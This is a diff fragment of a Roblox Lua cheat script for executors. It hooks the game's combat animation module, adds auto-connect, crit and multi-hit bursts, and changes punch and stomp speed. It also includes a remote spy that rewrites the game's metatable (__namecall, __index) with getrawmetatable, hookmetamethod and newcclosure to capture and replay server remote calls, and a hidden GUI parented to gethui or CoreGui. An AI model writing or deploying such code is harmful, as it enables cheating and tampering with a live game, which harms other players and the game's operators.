+				if child:IsA("Animation") then
+					local id = tostring(child.AnimationId):match("(%d+)$")
+					if id then set[id] = true end
+				end
+			end
+		end
+	end
+	if next(set) then vanillaIdSet = set end
+	return set
+end
+
+roleMap = nil
+function Style.vanillaRoles()
+	if roleMap then return roleMap end
+	local map = {}
+	local combat = Style.combatAnimations()
+	local styles = combat and combat:FindFirstChild("Styles")
+	if styles then
+		for _, style in ipairs(styles:GetChildren()) do
+			local m1Folder = style:FindFirstChild("M1s") or style:FindFirstChild("M1")
+			if m1Folder then
+				local animations = {}
+				for _, child in ipairs(m1Folder:GetChildren()) do
+					if child:IsA("Animation") then table.insert(animations, child) end
+				end
+				table.sort(animations, function(a, b)
+					local an = tonumber(a.Name:match("(%d+)$"))
+					local bn = tonumber(b.Name:match("(%d+)$"))
+					if an and bn and an ~= bn then return an < bn end
+					if an and not bn then return true end
+					if bn and not an then return false end
+					return a.Name < b.Name
+				end)
+				for index, animation in ipairs(animations) do
+					local id = tostring(animation.AnimationId):match("(%d+)$")
+					local namedIndex = tonumber(animation.Name:match("(%d+)$"))
+					if id then map[id] = { kind = "M1", index = namedIndex or index } end
+				end
+			end
+			local weave = style:FindFirstChild("Weave")
+			if weave then
+				for dir, direction in ipairs(WEAVE_DIRS) do
+					for _, child in ipairs(weave:GetChildren()) do
+						if child:IsA("Animation") and child.Name:lower():find(direction:lower(), 1, true) then
+							local id = tostring(child.AnimationId):match("(%d+)$")
+							if id then map[id] = { kind = "Weave", dir = dir } end
+							break
+						end
+					end
+				end
+			end
+			local idle = style:FindFirstChild("Idle")
+			if idle then
+				if idle:IsA("Animation") then
+					local id = tostring(idle.AnimationId):match("(%d+)$")
+					if id then map[id] = { kind = "Idle" } end
+				else
+					for _, child in ipairs(idle:GetDescendants()) do
+						if child:IsA("Animation") then
+							local id = tostring(child.AnimationId):match("(%d+)$")
+							if id then map[id] = { kind = "Idle" } end
+						end
+					end
+				end
+			end
+		end
+	end
+	if next(map) then roleMap = map end
+	return map
+end
+
+function Style.roleFor(id, animTrack)
+	local role = Style.vanillaRoles()[id]
+	if role then return role end
+	local name = tostring(animTrack and animTrack.Name or ""):lower()
+	if name == "" then return nil end
+	if name:find("weave", 1, true) then
+		for dir, direction in ipairs(WEAVE_DIRS) do
+			if name:find(direction:lower(), 1, true) then
+				return { kind = "Weave", dir = dir }
+			end
+		end
+		return { kind = "Weave", dir = 1 }
+	end
+	if name:find("idle", 1, true) or name:find("stance", 1, true) then
+		return { kind = "Idle" }
+	end
+	local m1 = name:match("m1[%s_%-]*(%d+)")
+	if m1 then return { kind = "M1", index = tonumber(m1) } end
+	if name:find("punch", 1, true) or name:find("m1", 1, true) then
+		return { kind = "M1", index = 1 }
+	end
+	return nil
+end
+
+function Style.isPackPunch(id)
+	local pack = STYLE_PACKS[state.stylePack]
+	if not pack then return false end
+	for _, punchId in ipairs(pack.Punches) do
+		if punchId == id then return true end
+	end
+	return false
+end
+
+function Style.packIds()
+	if styleState.packSet then return styleState.packSet end
+	local set = {}
+	local pack = STYLE_PACKS[state.stylePack]
+	if pack then
+		for _, id in ipairs(pack.Punches) do set[id] = true end
+		for _, id in ipairs(pack.Weaves) do set[id] = true end
+		if pack.Idle then set[pack.Idle] = true end
+	end
+	styleState.packSet = set
+	return set
+end
+
+function Style.stopVanilla()
+	if not Style.fistsOut() then return end
+	local animator = playingAnimator()
+	if not animator then return end
+	local ids = Style.vanillaIds()
+	local own = Style.packIds()
+	for _, animTrack in ipairs(animator:GetPlayingAnimationTracks()) do
+		local id = animationId(animTrack)
+		if ids[id] and not own[id] then
+			pcall(function() animTrack:Stop(0.15) end)
+		end
+	end
+end
+
+function Style.weaveKey(folder, direction)
+	local weave = folder and folder:FindFirstChild("Weave")
+	if not weave then return direction end
+	for _, child in ipairs(weave:GetChildren()) do
+		if child:IsA("Animation") and child.Name:lower():find(direction:lower(), 1, true) then
+			return child.Name
+		end
+	end
+	return direction
+end
+
+function Style.buildStyle(animator, styleName)
+	local pack = STYLE_PACKS[state.stylePack]
+	if not pack or not animator then return nil end
+
+	local base
+	if styleState.originalStyle then
+		local ok, result = pcall(styleState.originalStyle, animator, styleName)
+		if ok and type(result) == "table" then base = result end
+	end
+
+	local built = {}
+	if base then
+		for key, value in pairs(base) do built[key] = value end
+	end
+	built.M1s = {}
+	built.Weave = {}
+
+	local loaded = 0
+	for index = 1, #pack.Punches do
+		local animTrack = Style.loadTrack(animator, Style.anim(pack.Punches[index]))
+		if animTrack then
+			animTrack:AdjustSpeed(state.punchSpeed)
+			built.M1s[index] = animTrack
+			loaded = loaded + 1
+		end
+	end
+	if loaded == 0 then return base end
+
+	if base and type(base.M1s) == "table" then
+		for index = #pack.Punches + 1, #base.M1s do
+			built.M1s[index] = base.M1s[index]
+		end
+	end
+
+	local folder = Style.folderFor(styleName)
+	for dir, direction in ipairs(WEAVE_DIRS) do
+		local key = Style.weaveKey(folder, direction)
+		local animTrack = Style.loadTrack(animator, Style.anim(pack.Weaves[((dir - 1) % #pack.Weaves) + 1]))
+		if animTrack then built.Weave[key] = animTrack end
+	end
+
+	local weave = folder and folder:FindFirstChild("Weave")
+	if weave then
+		local extra = 0
+		for _, child in ipairs(weave:GetChildren()) do
+			if child:IsA("Animation") and built.Weave[child.Name] == nil then
+				extra = extra + 1
+				local animTrack = Style.loadTrack(animator, Style.anim(pack.Weaves[((extra - 1) % #pack.Weaves) + 1]))
+				if animTrack then built.Weave[child.Name] = animTrack end
+			end
+		end
+	end
+
+	if base and type(base.Weave) == "table" then
+		for key, animTrack in pairs(base.Weave) do
+			if built.Weave[key] == nil then built.Weave[key] = animTrack end
+		end
+	end
+
+	if pack.Idle then
+		local idle = Style.loadTrack(animator, Style.anim(pack.Idle))
+		if idle then
+			idle.Looped = true
+			built.Idle = idle
+		end
+	end
+
+	return built
+end
+
+function Style.buildSkin(animator, name)
+	local pack = STYLE_PACKS[state.stylePack]
+	if not pack or not animator then return nil end
+
+	local base
+	if styleState.originalSkin then
+		local ok, result = pcall(styleState.originalSkin, animator, name)
+		if ok and type(result) == "table" then base = result end
+	end
+
+	local built = {}
+	if base then
+		for key, value in pairs(base) do built[key] = value end
+	end
+	built.M1s = {}
+
+	local loaded = 0
+	for index = 1, #pack.Punches do
+		local animTrack = Style.loadTrack(animator, Style.anim(pack.Punches[index]))
+		if animTrack then
+			animTrack:AdjustSpeed(state.punchSpeed)
+			built.M1s[index] = animTrack
+			loaded = loaded + 1
+		end
+	end
+	if loaded == 0 then return base end
+
+	if base and type(base.M1s) == "table" then
+		for index = #pack.Punches + 1, #base.M1s do
+			built.M1s[index] = base.M1s[index]
+		end
+	end
+
+	if pack.Idle then
+		local idle = Style.loadTrack(animator, Style.anim(pack.Idle))
+		if idle then
+			idle.Looped = true
+			built.Idle = idle
+		end
+	end
+
+	return built
+end
+
+function Style.hook()
+	if styleState.hooked then return true end
+	local client = ReplicatedStorage:FindFirstChild("Client")
+	local combat = client and client:FindFirstChild("Combat")
+	local module = combat and combat:FindFirstChild("Animations")
+	if not module then return false end
+	local ok, mod = pcall(require, module)
+	if not ok or type(mod) ~= "table" or type(mod.Style) ~= "function" then return false end
+
+	styleState.module = mod
+	styleState.originalStyle = mod.Style
+	styleState.originalSkin = type(mod.Skin) == "function" and mod.Skin or nil
+
+	mod.Style = function(animator, name)
+		if not state.styleChanger or not STYLE_PACKS[state.stylePack] or not Style.fistsOut() then
+			return styleState.originalStyle(animator, name)
+		end
+		local bucket = styleState.cache[animator]
+		if not bucket then
+			bucket = {}
+			styleState.cache[animator] = bucket
+		end
+		local key = "S|" .. tostring(name) .. "|" .. state.stylePack
+		if bucket[key] == nil then
+			bucket[key] = Style.buildStyle(animator, name) or false
+		end
+		return bucket[key] or styleState.originalStyle(animator, name)
+	end
+
+	if styleState.originalSkin then
+		mod.Skin = function(animator, name)
+			if not state.styleChanger or not STYLE_PACKS[state.stylePack] or not Style.fistsOut() then
+				return styleState.originalSkin(animator, name)
+			end
+			local bucket = styleState.cache[animator]
+			if not bucket then
+				bucket = {}
+				styleState.cache[animator] = bucket
+			end
+			local key = "K|" .. tostring(name) .. "|" .. state.stylePack
+			if bucket[key] == nil then
+				bucket[key] = Style.buildSkin(animator, name) or false
+			end
+			return bucket[key] or styleState.originalSkin(animator, name)
+		end
+	end
+
+	styleState.hooked = true
+	return true
+end
+
+function Style.unhook()
+	local mod = styleState.module
+	if mod and styleState.hooked then
+		if styleState.originalStyle then mod.Style = styleState.originalStyle end
+		if styleState.originalSkin then mod.Skin = styleState.originalSkin end
+	end
+	styleState.hooked = false
+	styleState.module = nil
+	styleState.originalStyle = nil
+	styleState.originalSkin = nil
+end
+
+function Style.stopTracks()
+	for _, animTrack in ipairs(styleState.tracks) do
+		pcall(function() if animTrack.IsPlaying then animTrack:Stop(0.1) end end)
+	end
+	table.clear(styleState.tracks)
+	table.clear(styleState.trackCache)
+	if styleState.forcedIdle then
+		pcall(function() if styleState.forcedIdle.IsPlaying then styleState.forcedIdle:Stop(0.1) end end)
+		styleState.forcedIdle = nil
+	end
+end
+
+function Style.playIdle()
+	if not state.styleChanger or not Style.fistsOut() then return end
+	local animator = playingAnimator()
+	local pack = STYLE_PACKS[state.stylePack]
+	if not animator or not pack or not pack.Idle then return end
+	local forced = styleState.forcedIdle
+	if forced and forced.IsPlaying then return end
+	local animTrack = Style.getTrack(animator, pack.Idle)
+	if animTrack then
+		animTrack.Looped = true
+		pcall(function() animTrack:Play(0.2, 1, 1) end)
+		styleState.forcedIdle = animTrack
+	end
+end
+
+function Style.override(animTrack, roleOverride)
+	if not state.styleChanger or not Style.fistsOut() then return end
+	if not animTrack then return end
+	if styleState.overridden[animTrack] then return end
+	local pack = STYLE_PACKS[state.stylePack]
+	if not pack then return end
+	local sourceId = animationId(animTrack)
+	if not sourceId or Style.packIds()[sourceId] then return end
+	local role = roleOverride or Style.roleFor(sourceId, animTrack)
+	if not role then return end
+
+	local targetId
+	if role.kind == "M1" then
+		targetId = pack.Punches[((role.index - 1) % #pack.Punches) + 1]
+	elseif role.kind == "Weave" then
+		targetId = pack.Weaves[((role.dir - 1) % #pack.Weaves) + 1]
+	elseif role.kind == "Idle" then
+		targetId = pack.Idle
+	end
+	if not targetId then return end
+
+	local animator = playingAnimator()
+	if not animator then return end
+
+	local replacement = Style.getTrack(animator, targetId)
+	if not replacement then return end
+	styleState.overridden[replacement] = true
+	replacement.Looped = role.kind == "Idle"
+
+	pcall(function() animTrack:Stop(0.05) end)
+	pcall(function() replacement:Play(0.05) end)
+
+	if role.kind == "M1" then
+		pcall(function() replacement:AdjustSpeed(state.punchSpeed) end)
+	elseif role.kind == "Idle" then
+		styleState.forcedIdle = replacement
+	end
+end
+
+function Style.tick()
+	if not state.styleChanger then return end
+	if not Style.fistsOut() then return end
+	local animator = playingAnimator()
+	if not animator then return end
+
+	Style.stopVanilla()
+
+	local pack = STYLE_PACKS[state.stylePack]
+	if not pack then return end
+
+	local idleRunning = false
+	local own = Style.packIds()
+
+	for _, animTrack in ipairs(animator:GetPlayingAnimationTracks()) do
+		local id = animationId(animTrack)
+		if id == pack.Idle then
+			idleRunning = true
+			styleState.forcedIdle = animTrack
+		elseif id ~= "" and not own[id] then
+			local role = Style.roleFor(id, animTrack)
+			if role then Style.override(animTrack, role) end
+		end
+	end
+
+	if pack.Idle and not idleRunning then
+		Style.playIdle()
+	end
+end
+
+function Style.stopLoop()
+	if styleState.loop then
+		task.cancel(styleState.loop)
+		styleState.loop = nil
+	end
+end
+
+function Style.startLoop()
+	if styleState.loop then return end
+	styleState.loop = task.spawn(function()
+		while state.styleChanger do
+			pcall(Style.tick)
+			task.wait(0.1)
+		end
+		styleState.loop = nil
+	end)
+end
+
+function Style.applyFists(out)
+	if out == styleState.fists then return end
+	styleState.fists = out
+	table.clear(styleState.cache)
+	table.clear(styleState.overridden)
+	if out then
+		if state.styleChanger then
+			Style.stopTracks()
+			Style.stopVanilla()
+			task.wait(0.05)
+			Style.playIdle()
+			Style.startLoop()
+		end
+	else
+		Style.stopLoop()
+		Style.stopTracks()
+	end
+end
+
+function Style.scanFists(char)
+	if not char then return end
+	Style.applyFists(Style.fistsIn(char))
+	track(char.ChildAdded:Connect(function(child)
+		if child:IsA("Tool") then Style.applyFists(Style.fistsIn(char)) end
+	end))
+	track(char.ChildRemoved:Connect(function(child)
+		if child:IsA("Tool") then Style.applyFists(Style.fistsIn(char)) end
+	end))
+end
+
+function Style.ensureHook()
+	task.spawn(function()
+		for _ = 1, 60 do
+			if not state.styleChanger then return end
+			if Style.hook() then
+				if state.styleChanger then
+					table.clear(styleState.cache)
+					table.clear(styleState.overridden)
+					Style.stopVanilla()
+					task.wait(0.05)
+					Style.playIdle()
+					Style.startLoop()
+				end
+				return
+			end
+			task.wait(0.25)
+		end
+		if state.styleChanger then notify("Animations module never loaded") end
+	end)
+end
+
+function Style.set(enabled)
+	state.styleChanger = enabled
+	styleState.packSet = nil
+	if enabled then
+		vanillaIdSet = nil
+		roleMap = nil
+		if not Style.hook() then
+			notify("Animations module not found, retrying")
+			Style.ensureHook()
+			return
+		end
+		table.clear(styleState.cache)
+		table.clear(styleState.overridden)
+		if Style.fistsOut() then
+			Style.stopTracks()
+			Style.stopVanilla()
+			task.wait(0.05)
+			Style.playIdle()
+			Style.startLoop()
+		else
+			notify("Equip your fists to show the style")
+		end
+	else
+		Style.stopLoop()
+		Style.stopTracks()
+		table.clear(styleState.cache)
+		table.clear(styleState.overridden)
+		Style.stopVanilla()
+	end
+end
+
+function Style.refresh()
+	styleState.packSet = nil
+	table.clear(styleState.cache)
+	table.clear(styleState.overridden)
+	Style.stopTracks()
+	if not state.styleChanger then return end
+	if not Style.hook() then
+		Style.ensureHook()
+		return
+	end
+	if not Style.fistsOut() then return end
+	task.wait(0.05)
+	Style.stopVanilla()
+	Style.playIdle()
+	Style.startLoop()
+end
+
+speedNext = 0
+function Style.updateSpeeds(force)
+	if not force and os.clock() < speedNext then return end
+	speedNext = os.clock() + 0.1
+	local animator = playingAnimator()
+	if not animator then return end
+	for _, animTrack in ipairs(animator:GetPlayingAnimationTracks()) do
+		local id = animationId(animTrack)
+		if Style.isPackPunch(id) then
+			pcall(function() animTrack:AdjustSpeed(state.punchSpeed) end)
+		elseif state.punchEnabled and PUNCH_IDS[id] then
+			pcall(function() animTrack:AdjustSpeed(state.punchSpeed) end)
+		elseif state.stompEnabled and STOMP_IDS[id] then
+			pcall(function() animTrack:AdjustSpeed(state.stompSpeed) end)
+		end
+	end
+end
+
+animConnection = nil
+function hookAnimations(char)
+	local hum = char:WaitForChild("Humanoid", 5)
+	local animator = hum and hum:WaitForChild("Animator", 5)
+	if not animator then return end
+	if animConnection then animConnection:Disconnect() end
+	animConnection = animator.AnimationPlayed:Connect(function(animTrack)
+		Style.override(animTrack)
+
+		local id = animationId(animTrack)
+		if not id then return end
+
+		if isWeaveId(id) or tostring(animTrack.Name or ""):lower():find("weave", 1, true) then
+			CP.holdUntil = math.max(CP.holdUntil, os.clock() + 0.3)
+		end
+
+		if PUNCH_IDS[id] then
+			if Style.isPackPunch(id) or state.punchEnabled then
+				pcall(function() animTrack:AdjustSpeed(state.punchSpeed) end)
+			end
+			if state.autoConnect then task.defer(autoConnectHit) end
+			if state.critBooster then
+				fireCrit()
+			elseif state.punchMulti then
+				runBurst("punch", state.punchMultiCount, state.punchMultiInterval)
+			end
+		end
+
+		if STOMP_IDS[id] then
+			if state.stompEnabled then
+				pcall(function() animTrack:AdjustSpeed(state.stompSpeed) end)
+			end
+			if state.autoConnect then task.defer(autoConnectHit) end
+			if state.stompMulti then
+				runBurst("stomp", state.stompMultiCount, state.stompMultiInterval)
+			end
+			if state.heavyStomp then triggerStompMultiplier() end
+		end
+	end)
+	track(animConnection)
+end
+
+DevTools = {
+	gui = nil,
+	open = false,
+	spyRestores = nil,
+	watcher = nil,
+	results = {},
+	remotes = {},
+	seen = {},
+	filter = "",
+	prefix = false,
+	counter = 0,
+	assetList = nil,
+	remoteList = nil,
+	categories = { M1 = true, Weave = true, Idle = true },
+	styleFilter = "All Styles",
+}
+
+function devCopy(text)
+	if type(setclipboard) ~= "function" then
+		notify("Clipboard unavailable")
+		return
+	end
+	pcall(setclipboard, tostring(text))
+	notify("Copied")
+end
+
+function devSave(lines, name)
+	if type(writefile) ~= "function" then
+		notify("Executor cannot write files")
+		return
+	end
+	ensureFolder("bard")
+	local path = "bard/" .. name
+	local ok = pcall(writefile, path, table.concat(lines, "\n"))
+	notify(ok and ("Saved " .. path) or "Could not save file")
+end
+
+function devClosure(fn)
+	if type(newcclosure) == "function" then
+		local ok, wrapped = pcall(newcclosure, fn)
+		if ok and wrapped then return wrapped end
+	end
+	return fn
+end
+
+SERVICE_NAMES = {}
+for _, name in ipairs({
+	"Workspace", "Players", "ReplicatedStorage", "ReplicatedFirst", "ServerScriptService",
+	"ServerStorage", "StarterGui", "StarterPack", "StarterPlayer", "Lighting", "SoundService",
+	"Chat", "Teams", "CollectionService", "TweenService", "RunService", "MarketplaceService",
+	"TeleportService", "HttpService", "UserInputService", "ContextActionService", "GuiService",
+	"PathfindingService", "TextChatService", "VoiceChatService", "AssetService", "BadgeService",
+	"DataStoreService", "GroupService", "InsertService", "LocalizationService", "LogService",
+	"PhysicsService", "PolicyService", "ProximityPromptService", "ScriptContext", "SocialService",
+	"TestService", "VRService",
+}) do
+	SERVICE_NAMES[name] = true
+end
+
+function devArgSummary(...)
+	local count = select("#", ...)
+	local out = {}
+	for index = 1, math.min(count, 8) do
+		local value = select(index, ...)
+		local kind = typeof(value)
+		if kind == "string" then
+			out[index] = string.format("%q", tostring(value):sub(1, 48))
+		elseif kind == "number" or kind == "boolean" then
+			out[index] = tostring(value)
+		elseif kind == "Instance" then
+			out[index] = "nil --[[" .. value:GetFullName() .. "]]"
+		else
+			out[index] = "nil --[[" .. kind .. "]]"
+		end
+	end
+	if count > 8 then out[#out + 1] = "..." end
+	return out
+end
+
+function devSnippet(path, method, args)
+	local pieces = {}
+	for piece in path:gmatch("[^%.]+") do pieces[#pieces + 1] = piece end
+	local head = table.remove(pieces, 1)
+	local expr
+	if head == "game" then
+		local service = table.remove(pieces, 1)
+		if not service then return "-- " .. path end
+		if SERVICE_NAMES[service] then
+			expr = 'game:GetService("' .. service .. '")'
+		else
+			expr = 'game:FindFirstChild("' .. service .. '")'
+		end
+	else
+		expr = "game"
+	end
+	for _, piece in ipairs(pieces) do
+		expr = expr .. ':WaitForChild("' .. piece .. '")'
+	end
+	local signature = {}
+	for index, value in ipairs(args or {}) do signature[index] = value end
+	return "local remote = " .. expr .. "\nremote:" .. method .. "(" .. table.concat(signature, ", ") .. ")"
+end
+
+function devRemoteLabel(entry)
+	return entry.path .. " [" .. entry.method .. "] x" .. tostring(entry.count)
+end
+
+function DevTools.destroy()
+	if DevTools.gui then pcall(function() DevTools.gui:Destroy() end) end
+	DevTools.gui = nil
+	DevTools.assetList = nil
+	DevTools.remoteList = nil
+end
+
+function devRow(parent, text, onClick)
+	DevTools.counter = DevTools.counter + 1
+	local row = Instance.new("TextButton")
+	row.Size = UDim2.new(1, -8, 0, 26)
+	row.BackgroundColor3 = Color3.fromRGB(24, 24, 28)
+	row.BorderSizePixel = 0
+	row.TextXAlignment = Enum.TextXAlignment.Left
+	row.Text = " " .. tostring(text)
+	row.TextColor3 = Color3.fromRGB(228, 228, 235)
+	row.Font = Enum.Font.Code
+	row.TextSize = 13
+	row.TextTruncate = Enum.TextTruncate.AtEnd
+	row.LayoutOrder = DevTools.counter
+	row.Parent = parent
+	local corner = Instance.new("UICorner")
+	corner.CornerRadius = UDim.new(0, 4)
+	corner.Parent = row
+	row.MouseButton1Click:Connect(onClick)
+	return row
+end
+
+function devLayout(list)
+	for _, child in ipairs(list:GetChildren()) do
+		if child:IsA("UIListLayout") then child:Destroy() end
+	end
+	local layout = Instance.new("UIListLayout")
+	layout.Padding = UDim.new(0, 3)
+	layout.SortOrder = Enum.SortOrder.LayoutOrder
+	layout.Parent = list
+	layout:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function()
+		list.CanvasSize = UDim2.new(0, 0, 0, layout.AbsoluteContentSize.Y + 10)
+	end)
+	return layout
+end
+
+function devClearList(list)
+	if not list then return end
+	list:ClearAllChildren()
+	devLayout(list)
+end
+
+function DevTools.renderRemote(entry)
+	if not DevTools.gui or not entry then return end
+	local list = DevTools.remoteList
+	if not list then return end
+	if entry.row and entry.row.Parent then
+		entry.row.Text = " " .. devRemoteLabel(entry)
+		return
+	end
+	entry.row = devRow(list, devRemoteLabel(entry), function()
+		devCopy(devSnippet(entry.path, entry.method, entry.args))
+	end)
+end
+
+function devNoteRemote(remote, method, ...)
+	if not DevTools.open then return end
+	if typeof(remote) ~= "Instance" then return end
+	if not (remote:IsA("RemoteEvent") or remote:IsA("RemoteFunction") or remote:IsA("UnreliableRemoteEvent")) then
+		return
+	end
+
+	local path = remote:GetFullName()
+	local key = path .. "|" .. method
+	local entry = DevTools.seen[key]
+
+	if entry then
+		entry.count = entry.count + 1
+		if select("#", ...) > 0 then entry.args = devArgSummary(...) end
+		DevTools.renderRemote(entry)
+		return
+	end
+
+	if #DevTools.remotes >= 500 then return end
+	entry = { path = path, method = method, count = 1, args = devArgSummary(...) }
+	DevTools.seen[key] = entry
+	DevTools.remotes[#DevTools.remotes + 1] = entry
+	DevTools.renderRemote(entry)
+end
+
+function DevTools.applyRemoteFilter()
+	local needle = string.lower(DevTools.filter or "")
+	for _, entry in ipairs(DevTools.remotes) do
+		if entry.row and entry.row.Parent then
+			if needle == "" then
+				entry.row.Visible = true
+			else
+				entry.row.Visible = string.find(string.lower(entry.path), needle, 1, true) ~= nil
+			end
+		end
+	end
+end
+
+function devRecord(remote, method, ...)
+	pcall(devNoteRemote, remote, method, ...)
+end
+
+function DevTools.startWatcher()
+	if DevTools.watcher then return end
+	DevTools.watcher = game.DescendantAdded:Connect(function(obj)
+		if obj:IsA("RemoteEvent") or obj:IsA("RemoteFunction") or obj:IsA("UnreliableRemoteEvent") then
+			pcall(devNoteRemote, obj, "watch")
+		end
+	end)
+end
+
+function DevTools.stopWatcher()
+	if DevTools.watcher then
+		DevTools.watcher:Disconnect()
+		DevTools.watcher = nil
+	end
+end
+
+function DevTools.scan()
+	local found = 0
+	local ok = pcall(function()
+		for _, obj in ipairs(game:GetDescendants()) do
+			if obj:IsA("RemoteEvent") or obj:IsA("RemoteFunction") or obj:IsA("UnreliableRemoteEvent") then
+				local path = obj:GetFullName()
+				if not DevTools.seen[path .. "|watch"] then
+					devNoteRemote(obj, "watch")
+					found = found + 1
+				end
+			end
+		end
+	end)
+	if not ok then
+		notify("Scan failed")
+		return
+	end
+	DevTools.applyRemoteFilter()
+	notify(found .. " remote(s) found")
+end
+
+function DevTools.startSpy()
+	if DevTools.spyRestores then return true end
+
+	local restores = {}
+	local installed = false
+	local cache = setmetatable({}, { __mode = "k" })
+
+	local function hookMethod(mt, key, factory)
+		local original = mt[key]
+		if type(original) ~= "function" then return false end
+		local wrapper = factory(original)
+		if type(setreadonly) == "function" then pcall(setreadonly, mt, false) end
+		local wrote = pcall(function() mt[key] = wrapper end)
+		if type(setreadonly) == "function" then pcall(setreadonly, mt, true) end
+		if not wrote then return false end
+		restores[#restores + 1] = function()
+			if type(setreadonly) == "function" then pcall(setreadonly, mt, false) end
+			if mt[key] == wrapper then pcall(function() mt[key] = original end) end
+			if type(setreadonly) == "function" then pcall(setreadonly, mt, true) end
+		end
+		return true
+	end
+
+	if type(getrawmetatable) == "function" then
+		local okMt, mt = pcall(getrawmetatable, game)
+		if okMt and type(mt) == "table" then
+			installed = hookMethod(mt, "__namecall", function(original)
+				return devClosure(function(self, ...)
+					local method = getnamecallmethod()
+					if method == "FireServer" or method == "InvokeServer" or method == "FireAllClients" then
+						devRecord(self, method, ...)
+					end
+					return original(self, ...)
+				end)
+			end) or installed
+
+			installed = hookMethod(mt, "__index", function(original)
+				return devClosure(function(self, key)
+					local value = original(self, key)
+					if type(key) == "string" and type(value) == "function"
+						and (key == "FireServer" or key == "InvokeServer" or key == "FireAllClients")
+						and typeof(self) == "Instance" then
+						local bucket = cache[self]
+						if not bucket then
+							bucket = {}
+							cache[self] = bucket
+						end
+						local wrapped = bucket[key]
+						if not wrapped then
+							wrapped = devClosure(function(...)
+								devRecord(self, key, ...)
+								return value(...)
+							end)
+							bucket[key] = wrapped
+						end
+						return wrapped
+					end
+					return value
+				end)
+			end) or installed
+		end
+	end
+
+	if not installed and type(hookmetamethod) == "function" then
+		local okName, oldName = pcall(hookmetamethod, game, "__namecall", function(self, ...)
+			local method = getnamecallmethod()
+			if method == "FireServer" or method == "InvokeServer" or method == "FireAllClients" then
+				devRecord(self, method, ...)
+			end
+			return oldName(self, ...)
+		end)
+		if okName and oldName then installed = true end
+
+		local okIndex, oldIndex = pcall(hookmetamethod, game, "__index", function(self, key)
+			local value = oldIndex(self, key)
+			if type(key) == "string" and type(value) == "function"
+				and (key == "FireServer" or key == "InvokeServer" or key == "FireAllClients")
+				and typeof(self) == "Instance" then
+				local bucket = cache[self]
+				if not bucket then
+					bucket = {}
+					cache[self] = bucket
+				end
+				local wrapped = bucket[key]
+				if not wrapped then
+					wrapped = devClosure(function(...)
+						devRecord(self, key, ...)
+						return value(...)
+					end)
+					bucket[key] = wrapped
+				end
+				return wrapped
+			end
+			return value
+		end)
+		if okIndex and oldIndex then installed = true end
+	end
+
+	if not installed then
+		notify("Spy needs getrawmetatable or hookmetamethod")
+		return false
+	end
+
+	DevTools.spyRestores = restores
+	notify("Spy started")
+	return true
+end
+
+function DevTools.stopSpy()
+	if not DevTools.spyRestores then return end
+	for _, restore in ipairs(DevTools.spyRestores) do
+		pcall(restore)
+	end
+	DevTools.spyRestores = nil
+	notify("Spy stopped")
+end
+
+function DevTools.build()
+	DevTools.destroy()
+	local parent
+	pcall(function()
+		if type(gethui) == "function" then parent = gethui() end
+	end)
+	if not parent then pcall(function() parent = game:GetService("CoreGui") end) end
+	if not parent then parent = player:WaitForChild("PlayerGui") end
+
+	local gui = Instance.new("ScreenGui")
+	gui.Name = "curseDevTools"
+	gui.ResetOnSpawn = false
+	gui.IgnoreGuiInset = true
+	gui.DisplayOrder = 600
+	gui.Parent = parent
+	DevTools.gui = gui
+
+	local frame = Instance.new("Frame")
+	frame.Size = UDim2.fromOffset(620, 470)
+	frame.Position = UDim2.new(0.5, -310, 0.5, -235)
+	frame.BackgroundColor3 = Color3.fromRGB(16, 16, 19)
+	frame.BorderSizePixel = 0
+	frame.Active = true
+	frame.Draggable = true
+	frame.Parent = gui
+	local fCorner = Instance.new("UICorner")
+	fCorner.CornerRadius = UDim.new(0, 10)
+	fCorner.Parent = frame
+	local fStroke = Instance.new("UIStroke")
+	fStroke.Color = currentAccent
+	fStroke.Thickness = 1
+	fStroke.Transparency = 0.35
+	fStroke.Parent = frame
+
+	local title = Instance.new("TextLabel")
+	title.Size = UDim2.new(1, -80, 0, 34)
+	title.Position = UDim2.fromOffset(14, 4)
+	title.BackgroundTransparency = 1
+	title.Text = "dev tools"
+	title.TextXAlignment = Enum.TextXAlignment.Left
+	title.Font = Enum.Font.GothamBold
+	title.TextSize = 15
+	title.TextColor3 = currentAccent
+	title.Parent = frame
+
+	local close = Instance.new("TextButton")
+	close.Size = UDim2.fromOffset(26, 26)
+	close.Position = UDim2.new(1, -36, 0, 6)
+	close.BackgroundColor3 = Color3.fromRGB(34, 34, 38)
+	close.BorderSizePixel = 0
+	close.Text = "X"
+	close.Font = Enum.Font.GothamBold
+	close.TextSize = 13
+	close.TextColor3 = Color3.fromRGB(235, 235, 240)
+	close.Parent = frame
+	local cCorner = Instance.new("UICorner")
+	cCorner.CornerRadius = UDim.new(0, 6)
+	cCorner.Parent = close
+	close.MouseButton1Click:Connect(function() DevTools.close() end)
+
+	local function mkTab(text, x)
+		local button = Instance.new("TextButton")
+		button.Size = UDim2.fromOffset(112, 26)
+		button.Position = UDim2.fromOffset(x, 40)
+		button.BackgroundColor3 = Color3.fromRGB(28, 28, 32)
+		button.BorderSizePixel = 0
+		button.Text = text
+		button.Font = Enum.Font.GothamBold
+		button.TextSize = 12
+		button.TextColor3 = Color3.fromRGB(220, 220, 228)
+		button.Parent = frame
+		local corner = Instance.new("UICorner")
+		corner.CornerRadius = UDim.new(0, 6)
+		corner.Parent = button
+		return button
+	end
+
+	local assetTab = mkTab("Asset IDs", 14)
+	local remoteTab = mkTab("Remotes", 132)
+
+	local assetPage = Instance.new("Frame")
+	assetPage.Size = UDim2.new(1, -24, 1, -104)
+	assetPage.Position = UDim2.fromOffset(12, 74)
+	assetPage.BackgroundTransparency = 1
+	assetPage.Parent = frame
+
+	local remotePage = Instance.new("Frame")
+	remotePage.Size = UDim2.new(1, -24, 1, -104)
+	remotePage.Position = UDim2.fromOffset(12, 74)
+	remotePage.BackgroundTransparency = 1
+	remotePage.Visible = false
+	remotePage.Parent = frame
+
+	local function selectTab(which)
+		assetPage.Visible = which == "asset"
+		remotePage.Visible = which == "remote"
+		assetTab.BackgroundColor3 = which == "asset" and currentAccent or Color3.fromRGB(28, 28, 32)
+		remoteTab.BackgroundColor3 = which == "remote" and currentAccent or Color3.fromRGB(28, 28, 32)
+	end
+	assetTab.MouseButton1Click:Connect(function() selectTab("asset") end)
+	remoteTab.MouseButton1Click:Connect(function() selectTab("remote") end)
+
+	local function mkButton(parent, text, x, y, w, action)
+		local button = Instance.new("TextButton")
+		button.Size = UDim2.fromOffset(w, 26)
+		button.Position = UDim2.fromOffset(x, y)
+		button.BackgroundColor3 = Color3.fromRGB(30, 30, 35)
+		button.BorderSizePixel = 0
+		button.Text = text
+		button.Font = Enum.Font.GothamBold
